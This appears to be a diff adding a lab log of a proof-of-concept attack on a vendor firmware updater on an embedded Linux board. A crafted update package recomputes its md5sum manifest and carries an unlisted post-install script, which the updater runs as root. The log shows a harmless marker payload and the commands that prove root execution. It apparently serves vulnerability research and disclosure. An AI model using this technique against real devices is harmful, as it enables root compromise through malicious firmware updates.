@@ -1,0 +1,85 @@
+<<<B05-06-LAB boot1: sysinit.done=yes uptime=12.36s>>>
+<<<B05-06-LAB boot1: uid=0(root) gid=0(root)>>>
+<<<B05-06-LAB boot1: Linux 4.19.325 x86_64 board=PearlMini>>>
+--- mounts ---
+none on /tmp type tmpfs (rw,relatime)
+/dev/sda1 on /boot type ext4 (ro,sync,relatime)
+--- vendor updater scripts in the running rootfs ---
+7255e89e5d818ef7d029d843fdeb9561  /etc/scripts/unlocked/up2date
+20a033dc2e5ee792e649fb10652fc21b  /sbin/up2date
+ls: /etc/up2date.d: No such file or directory
+=== [A] negative control: listed file bootlogo.ppm modified, manifest NOT recomputed ===
+<<<B05-06-LAB run: /sbin/up2date /boot/b05-06-control.bfrm>>>
+Unpacking update...
+VERSIONS
+bootlogo.ppm
+grub.cfg
+md5sum
+up2date.pre
+Verifying update...
+/tmp/update/VERSIONS: OK
+/tmp/update/bootlogo.ppm: FAILED
+/tmp/update/grub.cfg: OK
+/tmp/update/up2date.pre: OK
+md5sum: WARNING: 1 of 4 computed checksums did NOT match
+Failed to verify firmware
+<<<B05-06-LAB [A] up2date exit code: 5>>>
+=== [B] PoC: bootlogo.ppm modified + manifest recomputed, plus unlisted up2date.post ===
+-rw-r--r--    1 1000     users    184811520 Dec 28 15:39 /boot/b05-06-poc.bfrm
+sha256 35bdd2e772c1b70181d1b9670707ac25df85d35d73016dfbf124f5b84b540d21  -
+--- members of the crafted package ---
+-rw-r--r-- root/root       496 2026-11-10 04:49:50 VERSIONS
+-rw-rw-r-- root/root   1152015 2026-11-10 04:49:50 bootlogo.ppm
+-rw-rw-r-- root/root       218 2026-11-10 04:49:50 grub.cfg
+-rw-rw-r-- root/root   8671744 2026-11-10 04:49:50 linux
+-rw-rw-r-- root/root       264 2026-11-10 04:49:50 md5sum
+-rw-r--r-- root/root 174972928 2026-11-10 04:49:50 rootfs.sfs
+-rwxrwxrwx root/root        42 2026-11-10 03:05:33 up2date.pre
+-rwxr-xr-x root/root       629 2026-11-10 03:05:33 up2date.post
+--- md5sum manifest inside the crafted package ---
+b448fdf820e8f7f6e9b8dd6ea248f9bd  VERSIONS
+cafcfd40ea0aa6e33bb4a1317a69bfa6  bootlogo.ppm
+acfffa75ce6cc95a043bf61a7797846f  grub.cfg
+180dced6e8c7b81f317a631bc5e92436  linux
+733697d7a3acf0eaf779e6244201d964  rootfs.sfs
+c9fc2fe309e6c2744b64d3237832fb22  up2date.pre
+--- vendor manifest for comparison (official /boot/md5sum) ---
+b448fdf820e8f7f6e9b8dd6ea248f9bd  VERSIONS
+2d97a93b3e856622e285494f25ce485a  bootlogo.ppm
+acfffa75ce6cc95a043bf61a7797846f  grub.cfg
+180dced6e8c7b81f317a631bc5e92436  linux
+733697d7a3acf0eaf779e6244201d964  rootfs.sfs
+c9fc2fe309e6c2744b64d3237832fb22  up2date.pre
+--- up2date.post (unlisted) ---
+#!/bin/sh
+# B05-06 proof-of-concept payload. This file is NOT listed in the package's md5sum manifest.
+# /etc/scripts/unlocked/up2date line 224 sources it as root after the files were moved to /boot.
+echo "B05-06-POC up2date.post: running as $(id) on $(cat /proc/sys/kernel/hostname), uptime $(cut -d ...[cut]
+mount -o remount,rw /boot
+echo "up2date.post ran as $(id -u) (uid) at $(cut -d' ' -f1 /proc/uptime)s uptime, kernel $(uname -r ...[cut]
+mount -o remount,ro /boot
+echo "B05-06-POC up2date.post: marker written to /boot/b05-06-poc-post-ran.txt: $(cat /boot/b05-06-p ...[cut]
+<<<B05-06-LAB run: /sbin/up2date /boot/b05-06-poc.bfrm>>>
+Unpacking update...
+VERSIONS
+bootlogo.ppm
+grub.cfg
+linux
+md5sum
+rootfs.sfs
+up2date.pre
+up2date.post
+Verifying update...
+/tmp/update/VERSIONS: OK
+/tmp/update/bootlogo.ppm: OK
+/tmp/update/grub.cfg: OK
+/tmp/update/linux: OK
+/tmp/update/rootfs.sfs: OK
+/tmp/update/up2date.pre: OK
+partition size: 268435456
+rootfs size: 174972928
+Substituting files. Do NOT interrupt...
+B05-06-POC up2date.post: running as uid=0(root) gid=0(root) on PLM00050601, uptime 20.27s
+B05-06-POC up2date.post: marker written to /boot/b05-06-poc-post-ran.txt: up2date.post ran as 0 (uid ...[cut]
+Update completed successfully. You can reboot the system.
+<<<B05-06-LAB [B] up2date exit code: 0>>>
